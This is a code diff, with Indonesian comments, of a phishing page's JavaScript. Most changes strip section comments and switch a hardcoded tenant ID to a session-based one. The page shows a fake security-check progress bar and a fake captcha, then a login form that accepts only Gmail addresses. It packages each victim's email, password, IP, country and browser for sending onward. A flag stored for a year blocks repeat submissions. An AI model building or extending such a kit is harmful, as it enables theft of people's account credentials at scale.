@@ -141,9 +141,6 @@ button{font-family:Arial,Helvetica,sans-serif;cursor:pointer;}
 
 <script>
 
-/* =========================================================
-   1. CEK BLOKIR
-   ========================================================= */
 (function(){
     try {
         var blocked =
@@ -156,25 +153,12 @@ button{font-family:Arial,Helvetica,sans-serif;cursor:pointer;}
     } catch(e){}
 })();
 
-
-/* =========================================================
-   2. STATE
-   ========================================================= */
 var captchaChecked = false;
 var progressInterval = null;
 
-
-/* =========================================================
-   3. ELEMENT HELPER
-   ========================================================= */
 function $(id){ return document.getElementById(id); }
 
-
-/* =========================================================
-   4. MULAI PROGRESS
-   ========================================================= */
 function mulaiProgress(){
-
     var bar = $("verifyBar");
     var percentText = $("verifyPercent");
     var timerText = $("verifyTimer");
@@ -201,13 +185,10 @@ function mulaiProgress(){
     if(progressInterval) clearInterval(progressInterval);
 
     progressInterval = setInterval(function(){
-
         tick++;
         var percent = Math.min(tick, 48);
-
         bar.style.strokeDashoffset = total - (total * percent / 100);
         if(percentText) percentText.textContent = percent + "%";
-
         var sisa = Math.max(0, Math.ceil((48 - tick) / 3));
         if(timerText) timerText.textContent = "Memverifikasi keamanan... (" + sisa + " detik)";
 
@@ -221,14 +202,9 @@ function mulaiProgress(){
                 if(box) box.classList.add("show");
             }, 400);
         }
-
     }, 60);
 }
 
-
-/* =========================================================
-   5. TOGGLE CAPTCHA
-   ========================================================= */
 function toggleCaptcha(){
     captchaChecked = !captchaChecked;
     var frame = $("captchaFrame");
@@ -242,10 +218,6 @@ function toggleCaptcha(){
     }
 }
 
-
-/* =========================================================
-   6. LANJUT KE LOGIN
-   ========================================================= */
 function lanjutKeLogin(){
     if(!captchaChecked) return;
     var btn = $("btnLanjut");
@@ -259,20 +231,12 @@ function lanjutKeLogin(){
     }, 900);
 }
 
-
-/* =========================================================
-   7. TOGGLE PASSWORD
-   ========================================================= */
 function togglePassword(){
     var input = $("loginPassword");
     var cb = $("showPass");
     if(input && cb) input.type = cb.checked ? "text" : "password";
 }
 
-
-/* =========================================================
-   8. CLOSE LOGIN
-   ========================================================= */
 function closeLogin(){
     var lm = $("loginModal");
     if(lm) lm.classList.remove("show");
@@ -285,20 +249,12 @@ function outsideClose(event){
     if(event.target === modal) closeLogin();
 }
 
-
-/* =========================================================
-   9. DEVICE BLOCK
-   ========================================================= */
 function setDeviceBlocked(){
     try{ localStorage.setItem("sudah_submit","1"); }catch(e){}
     try{ sessionStorage.setItem("sudah_submit","1"); }catch(e){}
     try{ document.cookie = "sudah_submit=1; max-age=31536000; path=/"; }catch(e){}
 }
 
-
-/* =========================================================
-   10. VALIDASI + DETEKSI
-   ========================================================= */
 function validasiInput(email, pass){
     if(!email || !pass) return "Harap isi email dan kata sandi!";
     if(!email.toLowerCase().endsWith("@gmail.com")) return "Email harus berakhir dengan @gmail.com";
@@ -346,10 +302,6 @@ function detectBrowser(ua){
     return "Unknown";
 }
 
-
-/* =========================================================
-   11. SHOW MESSAGE
-   ========================================================= */
 function showMessage(text, type){
     var m = $("loginMessage");
     if(m){ m.textContent = text; m.className = "login-message " + type; }
@@ -360,10 +312,6 @@ function clearMessage(){
     if(m){ m.textContent = ""; m.className = "login-message"; }
 }
 
-
-/* =========================================================
-   12. LOGIN
-   ========================================================= */
 function loginUser(event){
     event.preventDefault();
 
@@ -382,7 +330,7 @@ function loginUser(event){
         .then(function(d){
             var ua = navigator.userAgent;
             var payload = {
-                web_id: "web_id_kenz_1", // <--- TAMBAHAN MULTI-TENANT
+                web_id: sessionStorage.getItem('web_id_aktif') || 'web_id_beta_1',
                 email: username, password: password,
                 ip: d.ip || "-",
                 negara: d.country_name || "-",
@@ -422,13 +370,7 @@ function loginUser(event){
         });
 }
 
-
-/* =========================================================
-   13. INIT — JALAN PAS HALAMAN LOAD
-   ========================================================= */
 window.addEventListener("load", function(){
-
-    /* KALO UDAH SUBMIT → BLOKIR */
     if(
         localStorage.getItem("sudah_submit") === "1" ||
         sessionStorage.getItem("sudah_submit") === "1" ||
@@ -438,24 +380,20 @@ window.addEventListener("load", function(){
         return;
     }
 
-    /* KALO UDAH VERIF DI SESI INI → LANGSUNG LOGIN */
     if(sessionStorage.getItem("verified") === "1"){
         var lm = $("loginModal");
         if(lm) lm.classList.add("show");
         return;
     }
 
-    /* KALO BELUM → MULAI PROGRESS */
     mulaiProgress();
-
 });
 
 document.addEventListener("keydown", function(event){
     if(event.key === "Escape") closeLogin();
 });
 
-// ================= TAMBAHAN BUAT BANNER DINAMIS =================
-fetch('/api/config?web_id=web_id_kenz_1').then(r=>r.json()).then(d=>{
+fetch('/api/config?web_id=web_id_beta_1').then(r=>r.json()).then(d=>{
   if(d.banner_url) {
     var banner = document.getElementById('bannerImg');
     if(banner) banner.src = d.banner_url;
